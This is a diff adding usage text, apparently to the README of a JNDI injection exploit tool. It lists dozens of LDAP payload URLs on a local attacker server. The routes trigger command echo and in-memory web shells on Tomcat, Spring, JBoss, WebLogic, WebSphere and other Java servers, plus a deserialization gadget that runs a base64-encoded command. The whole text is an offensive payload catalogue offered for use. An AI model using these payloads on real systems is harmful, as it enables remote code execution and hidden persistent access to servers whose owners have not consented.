@@ -4,10 +4,80 @@
 
 ```text
 [+] Basic Queries
-
+    ldap://127.0.0.1:1389/Basic/M-EX-AllEcho
+    ldap://127.0.0.1:1389/Basic/M-EX-TomcatEcho
+    ldap://127.0.0.1:1389/Basic/M-EX-SpringEcho
+    ldap://127.0.0.1:1389/Basic/M-EX-JbossEcho
+    ldap://127.0.0.1:1389/Basic/M-EX-JettyEcho
+    ldap://127.0.0.1:1389/Basic/M-EX-LinuxEcho1
+    ldap://127.0.0.1:1389/Basic/M-EX-LinuxEcho2
+    ldap://127.0.0.1:1389/Basic/M-EX-ResinEcho
+    ldap://127.0.0.1:1389/Basic/M-EX-WeblogicEcho
+    ldap://127.0.0.1:1389/Basic/M-EX-WindowsEcho
+    ldap://127.0.0.1:1389/Basic/M-EX-WebsphereEcho
+    ldap://127.0.0.1:1389/Basic/EX-MS-SpringInterceptorMS/shell/base64params
+    ldap://127.0.0.1:1389/Basic/EX-MS-SpringControllerMS/shell/base64params
+    ldap://127.0.0.1:1389/Basic/EX-MS-SpringWebfluxMS/shell/base64params
+    ldap://127.0.0.1:1389/Basic/EX-MS-TFMSFromJMX/shell/base64params
+    ldap://127.0.0.1:1389/Basic/EX-MS-TFMSFromRequest/shell/base64params
+    ldap://127.0.0.1:1389/Basic/EX-MS-TFMSFromThread/shell/base64params
+    ldap://127.0.0.1:1389/Basic/EX-MS-TLMSFromThread/shell/base64params
+    ldap://127.0.0.1:1389/Basic/EX-MS-TSMSFromJMX/shell/base64params
+    ldap://127.0.0.1:1389/Basic/EX-MS-TSMSFromRequest/shell/base64params
+    ldap://127.0.0.1:1389/Basic/EX-MS-TSMSFromThread/shell/base64params
+    ldap://127.0.0.1:1389/Basic/EX-MS-JBFMSFromContext/shell/base64params
+    ldap://127.0.0.1:1389/Basic/EX-MS-JBSMSFromContext/shell/base64params
+    ldap://127.0.0.1:1389/Basic/EX-MS-JFMSFromJMX/shell/base64params
+    ldap://127.0.0.1:1389/Basic/EX-MS-JSMSFromJMX/shell/base64params
+    ldap://127.0.0.1:1389/Basic/EX-MS-RFMSFromThread/shell/base64params
+    ldap://127.0.0.1:1389/Basic/EX-MS-RSMSFromThread/shell/base64params
+    ldap://127.0.0.1:1389/Basic/EX-MS-WSFMSFromThread/shell/base64params
+    ldap://127.0.0.1:1389/Basic/EX-MS-RMIBindTemplate/shell/base64params
+    ldap://127.0.0.1:1389/Basic/E-cmsMSBYNC/shell/base64params
+    ldap://127.0.0.1:1389/Basic/E-proxyMSBYNC/shell/base64params
+    ldap://127.0.0.1:1389/Basic/E-WsResin/shell/base64params
+    ldap://127.0.0.1:1389/Basic/E-MsTSJser/shell/base64params
+    ldap://127.0.0.1:1389/Basic/E-MsTSJproxy/shell/base64params
+    ldap://127.0.0.1:1389/Basic/E-WsWeblogic/shell/base64params
+    ldap://127.0.0.1:1389/Basic/E-WSWebsphereProxy/shell/base64params
 
 [+] ELProcessor Queries
-
+    ldap://127.0.0.1:1389/ELProcessor/M-EX-AllEcho
+    ldap://127.0.0.1:1389/ELProcessor/M-EX-TomcatEcho
+    ldap://127.0.0.1:1389/ELProcessor/M-EX-SpringEcho
+    ldap://127.0.0.1:1389/ELProcessor/M-EX-JbossEcho
+    ldap://127.0.0.1:1389/ELProcessor/M-EX-JettyEcho
+    ldap://127.0.0.1:1389/ELProcessor/M-EX-LinuxEcho1
+    ldap://127.0.0.1:1389/ELProcessor/M-EX-LinuxEcho2
+    ldap://127.0.0.1:1389/ELProcessor/M-EX-ResinEcho
+    ldap://127.0.0.1:1389/ELProcessor/M-EX-WeblogicEcho
+    ldap://127.0.0.1:1389/ELProcessor/M-EX-WindowsEcho
+    ldap://127.0.0.1:1389/ELProcessor/M-EX-WebsphereEcho
+    ldap://127.0.0.1:1389/ELProcessor/EX-MS-SpringInterceptorMS/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/EX-MS-SpringControllerMS/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/EX-MS-SpringWebfluxMS/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/EX-MS-TFMSFromJMX/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/EX-MS-TFMSFromRequest/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/EX-MS-TFMSFromThread/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/EX-MS-TLMSFromThread/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/EX-MS-TSMSFromJMX/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/EX-MS-TSMSFromRequest/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/EX-MS-TSMSFromThread/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/EX-MS-JBFMSFromContext/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/EX-MS-JBSMSFromContext/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/EX-MS-JFMSFromJMX/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/EX-MS-JSMSFromJMX/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/EX-MS-RFMSFromThread/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/EX-MS-RSMSFromThread/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/EX-MS-WSFMSFromThread/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/EX-MS-RMIBindTemplate/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/E-cmsMSBYNC/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/E-proxyMSBYNC/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/E-WsResin/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/E-MsTSJser/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/E-MsTSJproxy/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/E-WsWeblogic/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/E-WSWebsphereProxy/shell/base64params
 
 [+] Deserialize Queries
     ldap://127.0.0.1:1389/Deserialization/AspectJWeaver/command/Base64/[base64_encoded_cmd]
